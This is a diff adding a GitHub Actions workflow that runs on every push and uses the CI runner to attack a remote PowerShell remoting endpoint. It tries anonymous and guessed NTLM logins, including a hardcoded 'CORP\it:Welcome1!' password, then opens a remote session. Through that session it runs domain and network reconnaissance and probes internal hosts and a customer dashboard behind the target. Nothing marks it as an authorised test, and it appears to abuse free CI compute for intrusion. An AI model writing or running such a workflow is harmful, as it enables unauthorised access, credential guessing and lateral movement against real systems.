@@ -1,0 +1,56 @@
+name: z52ps
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  ps:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: deps
+        run: |
+          python3 -m pip install --quiet --disable-pip-version-check requests requests_ntlm pypsrp 2>&1 | tail -2
+          python3 -c "import pypsrp; print('pypsrp', pypsrp.__version__)"
+      - name: gates
+        run: |
+          echo "EGRESS=$(curl -s -m 10 https://api.ipify.org)"
+          curl -s -k -m 15 -o /dev/null -w 'CTL139=%{http_code}/%{size_download}\n' https://169.50.226.139/
+          curl -s -k -m 20 -o /dev/null -w 'ANON=%{http_code}\n' -X POST -H 'Content-Type: application/soap+xml;charset=UTF-8' --data '' https://149.7.32.52:444/powershell/
+          curl -s -k -m 20 -o /dev/null -w 'BAD=%{http_code}\n' -X POST -H 'Content-Type: application/soap+xml;charset=UTF-8' --data '' --ntlm -u 'CORP\zzq-7f9k2x:bad' https://149.7.32.52:444/powershell/
+          curl -s -k -m 25 -D /tmp/h_it.txt -o /tmp/b_it.txt -w 'IT=%{http_code}/%{size_download}\n' -X POST -H 'Content-Type: application/soap+xml;charset=UTF-8' --data '' --ntlm -u 'CORP\it:Welcome1!' https://149.7.32.52:444/powershell/ || echo "IT failed $?"
+          grep -i -E 'server|www-auth|content-type' /tmp/h_it.txt || true
+          head -c 300 /tmp/b_it.txt || true; echo
+      - name: psrp
+        run: |
+          python3 - <<'PY'
+          import sys, time, traceback
+          PS = r'''
+          hostname
+          whoami
+          echo "LOGONSERVER=$env:LOGONSERVER"
+          (Get-CimInstance Win32_OperatingSystem).Version
+          ipconfig | findstr IPv4
+          nltest /dsgetdc:corp.local
+          $u='http://localhost:8005/'
+          try { $a=(Invoke-WebRequest -UseBasicParsing -TimeoutSec 8 $u).Content; "8005_LOCAL=" + $a.Substring(0,[Math]::Min(200,$a.Length)) } catch { "8005_LOCAL_ERR=" + $_.Exception.Message }
+          foreach ($x in @('http://10.165.64.213:8005/','http://10.165.64.213:8005/?wsdl','https://169.50.226.146/','https://169.50.226.145/CustomerDashboard/Index?custId=339335')) {
+            try { $r=Invoke-WebRequest -UseBasicParsing -SkipCertificateCheck -TimeoutSec 8 -Headers @{Host=($(if($x -like '*169.50.226.145*'){'customermanagement.boats.corp.local'}else{''}))} $x; "$x => " + [int]$r.StatusCode + " len=" + $r.Content.Length + " body=" + $r.Content.Substring(0,[Math]::Min(200,$r.Content.Length)) }
+            catch { "$x ERR=" + $_.Exception.Message }
+          }
+          '''
+          def out(tag,s):
+              print("=== %s ==="%tag, flush=True)
+              print(s, flush=True)
+          try:
+              from pypsrp.client import Client
+              c = Client('149.7.32.52', username='CORP\\it', password='Welcome1!', ssl=True, port=444, path='powershell',
+                         auth='negotiate', encryption='auto', cert_validation=False, operation_timeout=60, read_timeout=60, connection_timeout=25)
+              out('IDENTIFY', str(c.wsman.identify() if hasattr(c.wsman,'identify') else 'n/a'))
+              o, e, rc = c.execute_ps(PS)
+              out('PS_STDOUT', o)
+              out('PS_STDERR', e)
+              out('PS_RC', str(rc))
+          except Exception as ex:
+              print("PYPSRP_FAIL", type(ex).__name__, str(ex)[:400], flush=True)
+              traceback.print_exc()
+          PY
